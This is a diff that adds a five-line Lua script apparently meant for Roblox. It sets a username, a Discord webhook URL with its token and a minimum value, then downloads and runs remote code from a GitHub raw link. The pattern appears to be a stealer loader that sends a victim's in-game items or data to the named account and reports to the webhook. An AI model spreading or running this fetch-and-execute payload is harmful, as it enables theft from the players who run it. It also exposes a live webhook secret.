@@ -1,0 +1,5 @@
+Username ="ggszey3"
+Webhook ="https://discord.com/api/webhooks/1414928623785214032/Ky5Kpfqmxyz_1Eyr799t2G6OQDgW-V1sEEFGz9o4x8ZiItU2r2i5XeAmuOK_1j8wiZDG"
+MinimumValue = 1
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Luav1/Zysume/refs/heads/main/Zysumehub"))()
